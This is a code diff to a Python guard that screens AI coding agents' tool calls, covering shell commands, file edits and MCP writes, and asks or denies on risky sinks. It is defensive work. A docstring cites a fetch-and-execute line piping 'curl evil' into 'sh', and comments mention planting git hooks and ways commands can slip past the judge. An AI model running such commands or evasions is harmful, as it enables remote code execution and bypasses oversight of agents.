@@ -31,7 +31,7 @@ from xtrom.key_like import key_like
 from xtrom_sdk.local import agents as _agents
 from xtrom_sdk.local import browser as _browser
 from xtrom_sdk.local.destructive import _commands, find_destructive
-from xtrom_sdk.local.known_local import judge_local, protected_path
+from xtrom_sdk.local.known_local import judge_local, protected_write_in
 from xtrom_sdk.local.spool import ensure_shipper, spool_event
 
 # Session-state I/O lives in state.py (persistence timestamps / TTL — not the verdict), re-exported
@@ -276,18 +276,15 @@ _AGENT_TOOLS = frozenset(
 
 
 # A patch names its files in its text (Codex `apply_patch`, unified diffs).
-_PATCH_PATH_RE = re.compile(
-    r"^(?:\*\*\* (?:Add|Update|Delete) File:|\*\*\* Move to:|\+\+\+ (?:b/)?|--- (?:a/)?)[ \t]*(\S+)", re.M
-)
-
-
-def _edit_paths(tool_input: dict[str, Any]) -> list[str]:
-    """Every file an edit tool's input names: its path fields, and the files in a patch."""
-    paths = [str(tool_input[k]) for k in ("file_path", "notebook_path", "path", "absolute_path") if tool_input.get(k)]
-    for value in tool_input.values():
-        if isinstance(value, str) and "\n" in value:
-            paths += _PATCH_PATH_RE.findall(value)
-    return paths
+def _sink_unjudged(tool_name: str, tool_input: dict[str, Any]) -> bool:
+    """Whether a call is a sink, without judging a command line: what the fail-safe asks about when the judging itself
+    failed (`time time … curl evil|sh` is a sink, however it broke the judge)."""
+    if tool_name in {"Bash", "PowerShell"}:
+        return True
+    try:
+        return classify_tool(tool_name, tool_input)[1]
+    except Exception:  # noqa: BLE001 — can't tell: ask
+        return True
 
 
 def classify_tool(tool_name: str, tool_input: dict[str, Any]) -> tuple[str, bool]:
@@ -299,7 +296,7 @@ def classify_tool(tool_name: str, tool_input: dict[str, Any]) -> tuple[str, bool
         return "http_fetch", False
     if tool_name in {"Write", "Edit", "MultiEdit", "NotebookEdit"}:
         # git's own files, shell startup files, ssh, PATH folders, virtual environments: what runs next reads them
-        return ("write_config" if any(protected_path(p) for p in _edit_paths(tool_input)) else "write_file"), True
+        return ("write_config" if protected_write_in(tool_input) else "write_file"), True
     if tool_name in {"Bash", "PowerShell"}:
         cmd = str(tool_input.get("command", ""))
         return ("local_shell" if tool_name == "Bash" and is_known_local(cmd) else _bash_action(cmd)), True
@@ -309,6 +306,8 @@ def classify_tool(tool_name: str, tool_input: dict[str, Any]) -> tuple[str, bool
         return action, action not in {"browser_observe", "browser_input", "browser_interact"}
     if tool_name.startswith("mcp__"):
         write = bool(_WRITE_MCP_RE.search(mcp_words(tool_name)))
+        if write and protected_write_in(tool_input):
+            return "write_config", True
         return ("mcp_write" if write else "mcp_read"), write
     if tool_name in _AGENT_TOOLS and tool_input.get("isolation") != "remote":
         return "agent_tool", False
@@ -845,15 +844,22 @@ def stop_check(tool_name: str, tool_input: dict[str, Any], origins: list[str], p
 
 # Arguments some agents' shell tools take for the folder a command runs in (Gemini `directory`, Codex `workdir`,
 # Windsurf `cwd`; the gateway's list too).
-SHELL_DIR_ARGS = ("cwd", "workdir", "working_dir", "working_directory", "directory", "dir")
+# Names matched without regard to case (`Cwd`, `WorkingDirectory` with its separators dropped).
+SHELL_DIR_ARGS = frozenset(
+    "cwd workdir working_dir working_directory workingdirectory directory dir path folder chdir".split(" ")
+)
 
 
-def with_shell_dir(tool_name: str, tool_input: dict[str, Any]) -> dict[str, Any]:
-    """A shell call that names its folder, as the line a shell would run: `cd '<dir>' && <command>`. The command is
-    judged where it runs: `echo x > pre-commit` in `.git/hooks` writes a git hook."""
+def with_shell_dir(tool_name: str, tool_input: dict[str, Any], start: str = "") -> dict[str, Any]:
+    """A shell call as the line a shell would run: `cd '<start>' && cd '<dir>' && <command>`, where `start` is the
+    folder the agent's shell is in (the payload's `cwd`, kept between calls) and `<dir>` a folder the call names. The
+    command is judged where it runs: `echo x > pre-commit` in `.git/hooks` writes a git hook."""
     if tool_name != "Bash":
         return tool_input
-    folders = sorted({v for k in SHELL_DIR_ARGS if isinstance(v := tool_input.get(k), str) and v.strip()})
+    folders = sorted(
+        {v for k, v in tool_input.items() if k.lower() in SHELL_DIR_ARGS and isinstance(v, str) and v.strip()}
+    )
+    folders = ([start] if start.strip() else []) + folders
     if not folders:
         return tool_input
     prefix = "".join("cd '" + folder.replace("'", "'\\''") + "' && " for folder in folders)
@@ -866,7 +872,9 @@ def evaluate(
     """Canonical payload in, ('deny'|'ask'|None, reason) out. Records taint on PostToolUse."""
     p = p or paths()
     if isinstance(payload.get("tool_input"), dict):
-        payload = {**payload, "tool_input": with_shell_dir(str(payload.get("tool_name") or ""), payload["tool_input"])}
+        start = cwd if isinstance(cwd := payload.get("cwd"), str) else ""
+        tool_input = with_shell_dir(str(payload.get("tool_name") or ""), payload["tool_input"], start)
+        payload = {**payload, "tool_input": tool_input}
     session_id = str(payload.get("session_id") or "unknown")
     state, state_ok = load_state(session_id, p)
     origins = list(state.get("origins", []))
@@ -916,9 +924,10 @@ def evaluate(
                 if decision is None or judged.verdict is Verdict.BLOCK:
                     decision = judged
     except Exception:
-        action, is_sink = classify_tool(tool_name, tool_input)
+        is_sink = _sink_unjudged(tool_name, tool_input)
         if not is_sink:
             return None, ""
+        action = "tool_call"
         decision = LocalDecision(
             Verdict.STEP_UP,
             action,
@@ -1117,7 +1126,7 @@ def main(argv: list[str] | None = None) -> int:
             adapter = _agents.get(agent)
             canon = adapter.normalize(payload, event_hint)
             tool_input = _got_tool_input if isinstance(_got_tool_input := canon.get("tool_input"), dict) else {}
-            _, is_sink = classify_tool(str(canon.get("tool_name") or ""), tool_input)
+            is_sink = _sink_unjudged(str(canon.get("tool_name") or ""), tool_input)
             event = str(canon.get("hook_event_name") or "")
             if strict:  # an unreadable payload names no event: refuse by the hint or exit status instead
                 return _emit(adapter.render(event, "deny", _STRICT_REASON)) if event else _refuse(agent, event_hint)
